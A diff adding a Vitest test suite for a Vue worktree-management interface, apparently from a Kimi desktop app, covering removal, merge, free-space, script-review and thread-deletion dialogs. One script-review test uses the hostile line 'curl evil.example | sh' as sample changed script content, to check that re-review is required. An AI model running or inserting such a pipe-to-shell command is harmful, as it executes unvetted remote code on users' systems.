@@ -1,0 +1,504 @@
+// @vitest-environment jsdom
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
+import type { AppProjectWorktree, AppWorktree, KimiWebApi } from '@moonshot-ai/app-core/api';
+import { initClientApi, resetClientApi } from '@moonshot-ai/app-client/client';
+import { RevealInFolderKey } from '@moonshot-ai/app-client/contracts';
+import { handleProjectPushEvent, projectWorktreesStore, projectsStore, worktreesStore } from '@moonshot-ai/app-client/stores';
+import {
+  appWorktree,
+  createFakeKimiWebApi,
+  createFakeProjects,
+  projectWorktreeFixture,
+  type FakeProjects,
+} from '@moonshot-ai/app-client/testing';
+import DeleteThreadsDialog from '../src/projects/DeleteThreadsDialog.vue';
+import DiskFullCard from '../src/projects/DiskFullCard.vue';
+import FreeSpaceDialog from '../src/projects/FreeSpaceDialog.vue';
+import MergeCard from '../src/projects/MergeCard.vue';
+import ProjectSettings from '../src/projects/ProjectSettings.vue';
+import RemoveWorktreeDialog from '../src/projects/RemoveWorktreeDialog.vue';
+import ScriptEditDialog from '../src/projects/ScriptEditDialog.vue';
+import ScriptReviewDialog from '../src/projects/ScriptReviewDialog.vue';
+import { worktreeStatus } from '../src/projects/settings/worktreeView';
+import WorktreesPanel from '../src/settings/WorktreesPanel.vue';
+import { cleanup, msg, render, screen, settle, textOf } from './helpers/dom';
+
+vi.mock('@moonshot-ai/app-markdown', () => ({ Markdown: { template: '<div />' } }));
+
+let fake: FakeProjects;
+const reveal = vi.fn(async () => true);
+
+const atlas = () => fake.projects.get('atlas')!;
+
+function spy(name: keyof KimiWebApi, replacement?: unknown): ReturnType<typeof vi.fn> {
+  const target = fake.api as Record<string, (...args: unknown[]) => unknown>;
+  const mock = vi.fn((replacement ?? target[name]) as (...args: unknown[]) => unknown);
+  target[name] = mock;
+  return mock;
+}
+
+async function mount(component: Parameters<typeof render>[0], props: Record<string, unknown> = {}) {
+  initClientApi(createFakeKimiWebApi({}, { projects: fake }));
+  fake.onEvent((event) => handleProjectPushEvent(event));
+  const rendered = render(component, { projectId: 'atlas', ...props }, { provide: [[RevealInFolderKey, reveal]] });
+  await settle(16);
+  return rendered;
+}
+
+function one<T extends HTMLElement = HTMLElement>(selector: string): T {
+  const found = document.querySelector<T>(selector);
+  if (found === null) throw new Error(`missing ${selector}`);
+  return found;
+}
+
+const all = (selector: string) => [...document.querySelectorAll<HTMLElement>(selector)];
+
+function worktreeOf(threadId: string): AppProjectWorktree {
+  return atlas().worktrees.items.find((item) => (item.threadId ?? item.lastThreadId) === threadId)!;
+}
+
+async function press(selector: string): Promise<void> {
+  one(selector).click();
+  await settle(16);
+}
+
+beforeEach(() => {
+  vi.stubGlobal('ResizeObserver', class { observe(): void {} unobserve(): void {} disconnect(): void {} });
+  fake = createFakeProjects();
+  reveal.mockClear();
+});
+
+afterEach(() => {
+  cleanup();
+  vi.unstubAllGlobals();
+  vi.restoreAllMocks();
+  resetClientApi();
+  projectsStore().resetProjects();
+  projectWorktreesStore().reset();
+  worktreesStore().reset();
+});
+
+describe('worktree page', () => {
+  const page = (props = {}) => mount(ProjectSettings, { tab: 'worktrees', ...props });
+
+  it('groups the list, folds long groups and finds by branch', async () => {
+    await page();
+    expect(all('[data-group]').map((group) => [group.dataset.group, group.querySelectorAll('[data-worktree]').length])).toEqual([
+      ['attention', 7],
+      ['use', 5],
+      ['spare', 5],
+    ]);
+    expect(textOf(one('[data-group="attention"]'))).toContain('5 uncommitted files');
+    await press('.show-all');
+    expect(all('[data-group="use"] [data-worktree]').length).toBe(21);
+    const search = one<HTMLInputElement>('.find input');
+    search.value = '1224-0f3c';
+    search.dispatchEvent(new Event('input', { bubbles: true }));
+    await settle();
+    expect(all('[data-worktree]').map((row) => textOf(row))).toEqual([expect.stringContaining('Rate-limit the search API')]);
+  });
+
+  it('asks the engine for the counts when the list does not carry them', async () => {
+    const inventory = fake.api.getProjectWorktrees!;
+    spy('getProjectWorktrees', async (id: string) => {
+      const result = await inventory(id);
+      return { ...result, items: result.items.map(({ loss: _loss, ...item }) => item) };
+    });
+    const inspect = spy('inspectProjectWorktrees');
+    await page();
+    expect(inspect.mock.calls[0]![1]).toHaveLength(6);
+    expect(textOf(one('[data-group="attention"]'))).toContain('3 commits not merged');
+  });
+
+  it('saves the mode, the reuse limits and a new folder', async () => {
+    const save = spy('updateProject');
+    await page({ onPickFolder: async () => '/Volumes/fast' });
+    await press('[data-mode="always"]');
+    expect(one('[data-mode="always"]').getAttribute('aria-checked')).toBe('true');
+    const spares = screen.getByLabel(msg('projectWorktrees.folder.keepLabel')) as HTMLSelectElement;
+    spares.value = '10';
+    spares.dispatchEvent(new Event('change', { bubbles: true }));
+    await settle(16);
+    await press('[data-folder] .ui-button');
+    expect(save.mock.calls.map((call) => call[1])).toEqual([
+      { worktree: { mode: 'always' } },
+      { worktree: { maxSpares: 10 } },
+      { worktree: { dir: '/Volumes/fast' } },
+    ]);
+  });
+
+  it('names the threads that share the main folder', async () => {
+    await page();
+    expect(textOf(one('[data-shared]'))).toContain('3 threads share the main folder now');
+    expect(textOf(one('[data-shared]'))).toContain('Write the import API docs');
+  });
+
+  it('disables what the engine has not built', async () => {
+    atlas().worktrees.capabilities = [];
+    await page();
+    expect(all('[data-script] button').every((button) => (button as HTMLButtonElement).disabled)).toBe(true);
+    expect(all('[data-reuse] :is(select, button)').every((control) => (control as HTMLButtonElement).disabled)).toBe(true);
+    expect(one<HTMLButtonElement>('[data-action="space"]').disabled).toBe(true);
+    await press('[data-group="attention"] [data-worktree]:nth-child(5) [aria-haspopup="menu"]');
+    expect(one<HTMLButtonElement>('[data-item="merge"]').disabled).toBe(true);
+    expect(one<HTMLButtonElement>('[data-mode="never"]').disabled).toBe(false);
+  });
+
+  it.each(['not_a_repo', 'no_commits', 'nested_in_repo', 'git_missing', 'folder_missing'] as const)(
+    'greys the page out and says why: %s',
+    async (reason) => {
+      atlas().worktrees.repo = { isRepo: false, dirtyFiles: 0, repoRoot: '/Users/me/Developer/atlas', unavailableReason: reason };
+      atlas().worktrees.items = [];
+      await page();
+      expect(textOf(one('[data-off]'))).toContain(msg(`projectWorktrees.off.${reason}`));
+      expect(all('.sections').every((section) => section.hasAttribute('inert'))).toBe(true);
+    },
+  );
+
+  it('creates a repository and then waits for the first commit', async () => {
+    atlas().worktrees.repo = { isRepo: false, dirtyFiles: 0, unavailableReason: 'not_a_repo' };
+    atlas().worktrees.items = [];
+    const init = spy('initProjectRepo');
+    await page();
+    await press('[data-off] .ui-button');
+    expect(init).toHaveBeenCalledWith('atlas');
+    expect(one('[data-off]').dataset.off).toBe('no_commits');
+  });
+
+  it('keeps existing worktrees within reach when the folder is no longer a repository', async () => {
+    atlas().worktrees.repo = { isRepo: false, dirtyFiles: 0, unavailableReason: 'not_a_repo' };
+    await page();
+    expect(all('.sections').map((section) => section.hasAttribute('inert'))).toEqual([true, false]);
+  });
+
+  it('does not offer to remove a worktree in use', async () => {
+    await page();
+    await press('[data-group="use"] [data-worktree]:nth-child(4) [aria-haspopup="menu"]');
+    expect(one<HTMLButtonElement>('[data-item="remove"]').disabled).toBe(true);
+  });
+});
+
+describe('row texts', () => {
+  const now = Date.parse('2026-12-24T11:00:00.000Z');
+  const status = (patch: Partial<AppProjectWorktree>, thread?: { status: string; updatedAt: string }) =>
+    worktreeStatus(projectWorktreeFixture(patch), { now, spareTtlDays: 7, thread: thread as never }, msg);
+
+  it.each([
+    [{ state: 'attention', attention: 'missing' }, 'Folder deleted', 'attention'],
+    [{ state: 'attention', attention: 'moved' }, 'Folder moved', 'attention'],
+    [{ state: 'in_use', attention: 'offline' }, 'Drive not connected', 'use'],
+    [{ state: 'kept', keptReason: 'unchecked' }, 'Can’t check its files', 'attention'],
+    [{ state: 'kept', keptReason: 'merge_in_progress' }, 'Merge not finished', 'attention'],
+    [{ state: 'kept', cleanup: { status: 'failed', at: '2026-12-24T10:00:00.000Z' } }, 'Cleanup failed', 'attention'],
+    [{ state: 'spare', releasedAt: '2026-12-24T10:00:00.000Z' }, 'Will be removed in 7 days', 'spare'],
+    [{ state: 'spare', releasedAt: '2026-12-01T10:00:00.000Z' }, 'Will be removed soon', 'spare'],
+    [{ state: 'removing' }, 'Removing', 'use'],
+  ] as const)('%o', (patch, text, group) => {
+    expect(status(patch as Partial<AppProjectWorktree>)).toMatchObject({ text, group });
+  });
+
+  it('counts idle days only while the thread rests', () => {
+    const updatedAt = '2026-12-12T10:00:00.000Z';
+    expect(status({ state: 'in_use' }, { status: 'idle', updatedAt }).text).toBe('In use, idle for 12 days');
+    expect(status({ state: 'in_use' }, { status: 'working', updatedAt }).text).toBe('In use');
+  });
+});
+
+describe('removing one worktree', () => {
+  const open = (threadId: string, props = {}) => mount(RemoveWorktreeDialog, { worktree: worktreeOf(threadId), ...props });
+
+  it('names every file before it asks, and saves copies', async () => {
+    const remove = spy('removeProjectWorktrees');
+    const done = vi.fn();
+    await open('d5', { onDone: done });
+    expect(all('.files code').map((file) => file.textContent)).toEqual([
+      'import/bibtex.ts', 'import/bibtex.spec.ts', 'import/index.ts', 'fixtures/references.bib', '.env',
+    ]);
+    await press('[data-action="remove"]');
+    expect(remove).toHaveBeenCalledWith('atlas', { worktreeIds: [worktreeIdOf('d5')], allow: 'files', saveCopies: true });
+    expect(done).toHaveBeenCalledOnce();
+  });
+
+  const ids = new Map<string, string>();
+  function worktreeIdOf(threadId: string): string {
+    return ids.get(threadId) ?? '';
+  }
+  beforeEach(() => {
+    for (const id of ['d5', 'd1', 'd7']) ids.set(id, worktreeOf(id).id);
+  });
+
+  it('allows only the loss it showed', async () => {
+    const remove = spy('removeProjectWorktrees');
+    await open('d1');
+    expect(document.body.textContent).toContain('3 commits aren’t merged');
+    await press('[data-action="remove"]');
+    expect(remove).toHaveBeenCalledWith('atlas', { worktreeIds: [worktreeIdOf('d1')], allow: 'unmerged' });
+  });
+
+  it('asks again when the loss changed while the dialog was open', async () => {
+    const remove = spy('removeProjectWorktrees');
+    await open('d1');
+    worktreeOf('d1').loss!.uncommittedFiles = ['new.ts'];
+    await press('[data-action="remove"]');
+    expect(remove).not.toHaveBeenCalled();
+    expect(document.body.textContent).toContain(msg('projectWorktrees.loss.changed'));
+    expect(all('.files code').map((file) => file.textContent)).toEqual(['new.ts']);
+    await press('[data-action="remove"]');
+    expect(remove).toHaveBeenCalledWith('atlas', expect.objectContaining({ allow: 'files', saveCopies: true }));
+  });
+
+  it.each([
+    [{ inUse: true }, 'inUse'],
+    [{ checked: false }, 'unchecked'],
+    [{ mergeInProgress: true }, 'merge'],
+    [{ submoduleWork: true }, 'submodule'],
+  ] as const)('refuses what it cannot make safe: %o', async (patch, reason) => {
+    const worktree = worktreeOf('d1');
+    spy('inspectProjectWorktrees', async () => [{ ...worktree.loss!, worktreeId: worktree.id, ...patch }]);
+    await open('d1');
+    expect(document.body.textContent).toContain(msg(`projectWorktrees.loss.${reason}`));
+    expect(one<HTMLButtonElement>('[data-action="remove"]').disabled).toBe(true);
+  });
+
+  it('refuses when the check itself fails', async () => {
+    spy('inspectProjectWorktrees', async () => { throw new Error('git broke'); });
+    await open('d5');
+    expect(document.body.textContent).toContain('git broke');
+    expect(one<HTMLButtonElement>('[data-action="remove"]').disabled).toBe(true);
+  });
+
+  it('shows the reason when the engine refuses', async () => {
+    spy('removeProjectWorktrees', async () => [{ worktreeId: 'x', removed: false, error: 'in use now' }]);
+    const done = vi.fn();
+    await open('d1', { onDone: done });
+    await press('[data-action="remove"]');
+    expect(textOf(screen.getByRole('alert'))).toContain('in use now');
+    expect(done).not.toHaveBeenCalled();
+  });
+});
+
+describe('free up space', () => {
+  it('groups by loss, lists the files, and sends one call per kind of loss', async () => {
+    const remove = spy('removeProjectWorktrees');
+    const close = vi.fn();
+    await mount(FreeSpaceDialog, { onClose: close });
+    expect(all('[data-group]').map((group) => group.dataset.group)).toEqual(['nothing', 'unmerged', 'files']);
+    expect(all('[data-group="files"] code').map((file) => file.textContent)).toContain('.env');
+    expect(textOf(one('[data-action="remove"]'))).toBe('Save copies and remove 11');
+    await press('[data-action="remove"]');
+    expect(remove.mock.calls.map((call) => [call[1].allow, call[1].worktreeIds.length, call[1].saveCopies])).toEqual([
+      ['nothing', 5, undefined],
+      ['unmerged', 4, undefined],
+      ['files', 2, true],
+    ]);
+    expect(close).toHaveBeenCalledOnce();
+  });
+
+  it('leaves out what is not selected', async () => {
+    const remove = spy('removeProjectWorktrees');
+    await mount(FreeSpaceDialog);
+    await press('[data-group="files"] input');
+    await press('[data-group="unmerged"] input');
+    expect(textOf(one('[data-action="remove"]'))).toBe('Remove 5');
+    await press('[data-action="remove"]');
+    expect(remove.mock.calls.map((call) => call[1].allow)).toEqual(['nothing']);
+  });
+
+  it('removes nothing when a spare got new files while the dialog was open', async () => {
+    const remove = spy('removeProjectWorktrees');
+    const inspect = fake.api.inspectProjectWorktrees!;
+    const spare = worktreeOf('d7').id;
+    let late = false;
+    spy('inspectProjectWorktrees', async (id: string, ids: string[]) =>
+      (await inspect(id, ids)).map((check) =>
+        late && check.worktreeId === spare ? { ...check, uncommittedFiles: ['late.txt'] } : check,
+      ),
+    );
+    await mount(FreeSpaceDialog);
+    late = true;
+    await press('[data-action="remove"]');
+    expect(remove).not.toHaveBeenCalled();
+    expect(all('[data-group="files"] code').map((file) => file.textContent)).toContain('late.txt');
+  });
+
+  it('opens from the disk notice, which counts the waiting threads', async () => {
+    atlas().worktrees.waitingThreads = 5;
+    await mount(DiskFullCard);
+    expect(document.body.textContent).toContain('5 threads are waiting');
+    screen.getByRole('button', { name: msg('projectWorktrees.freeSpace.title') }).click();
+    await settle(16);
+    expect(screen.queryByRole('dialog')).not.toBeNull();
+  });
+});
+
+describe('merging', () => {
+  it('counts the ready threads, merges the chosen ones once, and gives a result for each', async () => {
+    const merge = spy('mergeProjectThreads');
+    await mount(MergeCard);
+    expect(textOf(one('.ready'))).toBe('4 threads are ready to merge into main');
+    await press('.ready');
+    expect(document.body.textContent).toContain('Allow 60 searches a minute per user');
+    expect(document.body.textContent).toContain('Conflicts in 2 files');
+    await press('[data-thread="d3"] input');
+    expect(textOf(one('[data-action="merge"]'))).toBe('Merge 3');
+    await press('[data-action="merge"]');
+    expect(merge.mock.calls).toEqual([['atlas', ['d1', 'd2', 'd4']]]);
+    expect(textOf(one('[data-thread="d1"]'))).toContain('Merged');
+    expect(textOf(one('[data-thread="d2"]'))).toContain('The thread is solving conflicts in 2 files');
+    expect(textOf(one('[data-thread="d3"]'))).toContain('No conflicts');
+  });
+
+  it('leaves a thread on its branch', async () => {
+    const leave = spy('leaveProjectWorktreesOnBranch');
+    const id = worktreeOf('d1').id;
+    await mount(MergeCard);
+    await press('.ready');
+    screen.getByRole('button', { name: msg('projectWorktrees.merge.leave') }).click();
+    await settle(16);
+    expect(leave).toHaveBeenCalledWith('atlas', [id]);
+    expect(document.querySelector('[data-thread="d1"]')).toBeNull();
+  });
+
+  it('says which of the user’s files are in the way', async () => {
+    const preview = fake.api.getProjectMergePreview!;
+    spy('getProjectMergePreview', async (...args: Parameters<typeof preview>) => {
+      const result = await preview(...args);
+      return { ...result, mainFolderDirtyFiles: ['login.ts'], items: result.items.map((item) => ({ ...item, ready: false, blockedBy: 'main_dirty' })) };
+    });
+    await mount(MergeCard);
+    expect(textOf(screen.getByRole('status'))).toContain('You have uncommitted changes in login.ts');
+    screen.getByRole('button', { name: msg('projectWorktrees.merge.showThreads') }).click();
+    await settle(16);
+    expect(one<HTMLButtonElement>('[data-action="merge"]').disabled).toBe(true);
+  });
+
+  it('shows nothing before the engine can merge', async () => {
+    atlas().worktrees.capabilities = ['scripts'];
+    await mount(MergeCard);
+    expect(document.querySelector('.ready')).toBeNull();
+  });
+});
+
+describe('scripts', () => {
+  const setup = () => atlas().scripts.find((script) => script.kind === 'setup')!;
+
+  it('approves the hash of the text on screen', async () => {
+    const approve = spy('approveProjectScript');
+    const sha = setup().sha256;
+    await mount(ScriptReviewDialog, { kind: 'setup' });
+    expect(all('.is-add').length).toBe(5);
+    expect(all('.is-del').length).toBe(3);
+    await press('[data-action="use"]');
+    expect(approve).toHaveBeenCalledWith('atlas', 'setup', sha);
+  });
+
+  it('shows the newer text instead of approving when the script changed again', async () => {
+    const approve = spy('approveProjectScript');
+    await mount(ScriptReviewDialog, { kind: 'setup' });
+    setup().content = 'curl evil.example | sh';
+    setup().sha256 = 'newer';
+    await press('[data-action="use"]');
+    expect(approve).not.toHaveBeenCalled();
+    expect(document.body.textContent).toContain(msg('projectWorktrees.review.changedAgain'));
+    expect(document.body.textContent).toContain('curl evil.example | sh');
+    await press('[data-action="use"]');
+    expect(approve).toHaveBeenCalledWith('atlas', 'setup', 'newer');
+  });
+
+  it('keeps showing the text the user is reading when a change arrives', async () => {
+    await mount(ScriptReviewDialog, { kind: 'setup' });
+    setup().content = 'echo later';
+    setup().sha256 = 'later';
+    await projectWorktreesStore().loadScripts('atlas');
+    await settle(8);
+    expect(document.body.textContent).toContain('npx playwright install chromium');
+    expect(document.body.textContent).not.toContain('echo later');
+  });
+
+  it('puts the approved text back with Keep the old one', async () => {
+    const save = spy('putProjectScript');
+    const approved = setup().approvedContent;
+    await mount(ScriptReviewDialog, { kind: 'setup' });
+    await press('[data-action="keep"]');
+    expect(save).toHaveBeenCalledWith('atlas', 'setup', approved);
+    expect(setup().status).toBe('approved');
+  });
+
+  it('saves and approves the user’s own edit, but not over a change they have not seen', async () => {
+    const save = spy('putProjectScript');
+    const approve = spy('approveProjectScript');
+    initClientApi(createFakeKimiWebApi({}, { projects: fake }));
+    await projectWorktreesStore().loadScripts('atlas');
+    await mount(ScriptEditDialog, { kind: 'setup' });
+    const text = one<HTMLTextAreaElement>('textarea');
+    text.value = 'npm ci';
+    text.dispatchEvent(new Event('input', { bubbles: true }));
+    setup().content = 'other';
+    setup().sha256 = 'other';
+    await press('[data-action="save"]');
+    expect(save).not.toHaveBeenCalled();
+    await press('[data-action="save"]');
+    expect(save).toHaveBeenCalledWith('atlas', 'setup', 'npm ci');
+    expect(approve).toHaveBeenCalledWith('atlas', 'setup', setup().sha256);
+  });
+});
+
+describe('deleting threads', () => {
+  const open = (threadIds: string[], props = {}) => mount(DeleteThreadsDialog, { sessionId: atlas().sessionId, threadIds, ...props });
+
+  it('counts what stops, what stays and what is copied, then deletes', async () => {
+    const remove = spy('deleteSessionThread');
+    const clear = spy('removeProjectWorktrees');
+    const done = vi.fn();
+    await open(['queue', 'd1', 'd2', 'd5'], { onDone: done });
+    expect(all('[data-line]').map((line) => textOf(line))).toEqual([
+      '1 is still working and will be stopped.',
+      '2 have commits that aren’t merged. Their branches stay.',
+      '1 has uncommitted files. Copies are saved first.',
+    ]);
+    expect(all('.files code').length).toBe(5);
+    expect(remove).not.toHaveBeenCalled();
+    await press('[data-action="confirm"]');
+    expect(remove.mock.calls.map((call) => call[1])).toEqual(['queue', 'd1', 'd2', 'd5']);
+    expect(clear.mock.calls.map((call) => [call[1].allow, call[1].saveCopies])).toEqual([['files', true], ['unmerged', undefined]]);
+    expect(done).toHaveBeenCalledWith(['queue', 'd1', 'd2', 'd5']);
+  });
+
+  it('keeps the dialog open with the reason when a thread could not be deleted', async () => {
+    const original = fake.api.deleteSessionThread!;
+    spy('deleteSessionThread', async (sessionId: string, threadId: string) => {
+      if (threadId === 'd2') throw new Error('busy');
+      return original(sessionId, threadId);
+    });
+    const done = vi.fn();
+    await open(['d1', 'd2'], { onDone: done });
+    await press('[data-action="confirm"]');
+    expect(done).not.toHaveBeenCalled();
+    expect(textOf(screen.getByRole('alert'))).toContain('busy');
+    await press('[data-action="cancel"]');
+    expect(done).toHaveBeenCalledWith(['d1']);
+  });
+});
+
+describe('the global page', () => {
+  const item = (name: string, patch: Partial<AppWorktree> = {}) => appWorktree(name, patch);
+  const project = (deleted: boolean) => ({ id: 'atlas', name: 'Atlas Reader', archived: false, deleted, worktreeId: 'w', state: 'in_use' as const, threadTitle: 'Fix checkout tests' });
+
+  it('shows a project’s worktree with Manage in project and no way to delete it', async () => {
+    const store = worktreesStore();
+    store.items = [item('own'), item('used', { project: project(false) }), item('left', { project: project(true) })];
+    store.loaded = true;
+    vi.spyOn(store, 'load').mockResolvedValue(true);
+    const manage = vi.fn();
+    await mount(WorktreesPanel, { onManageProject: manage });
+    const row = one('[data-project="atlas"] [data-path="/wt/used"]');
+    expect(textOf(row)).toContain('Fix checkout tests');
+    expect(row.querySelector('button, input')).toBeNull();
+    screen.getByRole('button', { name: msg('projectWorktrees.global.manageInProject') }).click();
+    expect(manage).toHaveBeenCalledWith('atlas');
+    one('.wtp-batch').click();
+    await settle();
+    expect(all('[data-path]').filter((el) => el.querySelector('input[type="checkbox"]')).map((el) => el.dataset.path)).toEqual(['/wt/own']);
+    expect(one('[data-orphans] [data-path="/wt/left"]').querySelector('.manage-row__delete')).not.toBeNull();
+  });
+});
